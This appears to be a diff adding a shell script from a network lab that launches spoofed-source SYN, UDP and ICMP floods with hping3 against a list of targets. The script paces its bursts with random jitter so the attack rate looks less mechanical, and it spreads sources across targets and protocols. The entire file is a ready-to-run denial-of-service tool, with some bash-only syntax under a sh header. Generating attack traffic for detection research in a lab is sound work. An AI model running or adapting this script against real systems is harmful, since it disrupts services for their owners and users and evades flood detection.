@@ -1,0 +1,86 @@
+#!/bin/sh
+# Attacker machine: flood each target from every assigned source IP,
+# cycling through SYN, UDP, and ICMP, with jittered pacing instead of an
+# unpaced --flood, so the aggregate rate has real window to window
+# amplitude instead of a mechanically flat, hardware bound ceiling.
+# Requires: assign_ips.sh already run, and targets.txt copied over from
+# the target VM's /tmp/targets.txt (setup_targets.sh output).
+#
+# Usage: sudo ./attack_mp [targets_file] [source_ips_file] [duration_seconds]
+
+set -e
+TARGETS_FILE="${1:-/tmp/targets.txt}"
+SOURCES_FILE="${2:-/tmp/source_ips.txt}"
+DURATION="${3:-150}"
+
+if [[ ! -f "$TARGETS_FILE" ]] || [[ ! -f "$SOURCES_FILE" ]]; then
+    echo "Missing $TARGETS_FILE or $SOURCES_FILE" >&2
+    exit 1
+fi
+
+mapfile -t TARGETS < "$TARGETS_FILE"
+mapfile -t SOURCES < "$SOURCES_FILE"
+PROTOCOLS=("syn" "udp" "icmp")
+
+PIDS=()
+i=0
+
+# Random-length paced bursts separated by random pauses, replacing a
+# single continuous --flood stream. --flood sends as fast as the machine
+# can with no timing structure at all, which bottlenecks on hardware
+# throughput and produces an almost perfectly flat rate; -i/-c bursts
+# with jittered gaps between them do not.
+jittered_flood() {
+    local src="$1" dst_ip="$2" dst_port="$3" proto="$4"
+    # Stagger source start so sources don't all begin in lockstep.
+    sleep "$(( RANDOM % 8 ))"
+    while true; do
+        interval=$(( (RANDOM % 4500) + 500 ))          # 500-5000us -> ~200-2000pps
+        burst_secs=$(( (RANDOM % 9) + 3 ))              # 3-12s on
+        count=$(( burst_secs * 1000000 / interval ))
+        case "$proto" in
+            syn)
+                hping3 -S -p "$dst_port" -a "$src" -i "u${interval}" -c "$count" "$dst_ip" \
+                    >> "/tmp/flood_${src}_syn.log" 2>&1 || true
+                ;;
+            udp)
+                hping3 --udp -p "$dst_port" -a "$src" -i "u${interval}" -c "$count" "$dst_ip" \
+                    >> "/tmp/flood_${src}_udp.log" 2>&1 || true
+                ;;
+            icmp)
+                # ICMP has no port concept, ignores dst_port.
+                hping3 --icmp -a "$src" -i "u${interval}" -c "$count" "$dst_ip" \
+                    >> "/tmp/flood_${src}_icmp.log" 2>&1 || true
+                ;;
+        esac
+        sleep "$(( (RANDOM % 5) + 1 ))"                  # 1-5s off
+    done
+}
+
+# Distribute source IPs round-robin across targets and protocols so the
+# attack is spread (high entropy) rather than all sources hammering one
+# target with one protocol.
+for src in "${SOURCES[@]}"; do
+    target="${TARGETS[$((i % ${#TARGETS[@]}))]}"
+    dst_ip="${target%:*}"
+    dst_port="${target##*:}"
+    proto="${PROTOCOLS[$((i % ${#PROTOCOLS[@]}))]}"
+
+    jittered_flood "$src" "$dst_ip" "$dst_port" "$proto" &
+    PIDS+=($!)
+
+    i=$((i + 1))
+done
+
+echo "Started ${#PIDS[@]} jittered flood workers across ${#TARGETS[@]} targets and ${#PROTOCOLS[@]} protocols (syn/udp/icmp)."
+echo "Running for ${DURATION}s..."
+sleep "$DURATION"
+
+echo "Stopping flood..."
+# Reach both the wrapper loop (PIDS) and whatever hping3 burst it is
+# currently running (its child), since a bare kill on the wrapper does
+# not take the in-progress hping3 process down with it.
+kill "${PIDS[@]}" 2>/dev/null || true
+pkill -P "${PIDS[@]}" 2>/dev/null || true
+echo "Done."
+
